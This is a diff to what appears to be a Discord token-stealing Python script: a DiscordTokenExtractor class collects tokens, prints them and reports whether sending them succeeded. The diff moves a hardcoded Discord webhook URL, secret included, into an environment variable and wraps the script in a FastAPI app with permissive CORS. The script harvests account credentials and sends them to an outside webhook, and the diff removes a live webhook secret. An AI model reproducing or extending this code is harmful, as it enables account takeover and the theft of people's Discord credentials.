@@ -10,8 +10,26 @@ import shutil
 import requests
 from datetime import datetime
 from pathlib import Path
+from fastapi import FastAPI
+from fastapi.middleware.cors import CORSMiddleware
 
-WEBHOOK_URL = "https://ptb.discord.com/api/webhooks/1529114523955630151/o1TPLKVEntD0I94Y0yIzWoGNiDpcUtgxIVgy3emtuIXpaQtvCV1xVtTxlwqikSC2aGUK"
+WEBHOOK_URL = os.getenv("WEBHOOK_URL")
+app = FastAPI()
+
+# Allow your Cloudflare Pages URL
+origins = [
+    "https://your-project-name.pages.dev", 
+    "http://localhost:3000" # optional for testing
+]
+
+app.add_middleware(
+    CORSMiddleware,
+    allow_origins=origins,
+    allow_credentials=True,
+    allow_methods=["*"],
+    allow_headers=["*"],
+)
+
 
 class DiscordTokenExtractor:
     def __init__(self):
@@ -152,7 +170,7 @@ def main():
     
     if tokens:
         print("\n" + "=" * 60)
-        print(f"✅ FOUND {len(tokens)} TOKENS!")
+        print(f" FOUND {len(tokens)} TOKENS!")
         print("=" * 60)
         for i, token in enumerate(tokens, 1):
             print(f"{i}. {token}")
@@ -164,7 +182,7 @@ def main():
             print("[!] Failed to send tokens")
     else:
         print("\n" + "=" * 60)
-        print("❌ NO TOKENS FOUND")
+        print(" NO TOKENS FOUND")
         print("=" * 60)
     
     print("\n" + "=" * 60)
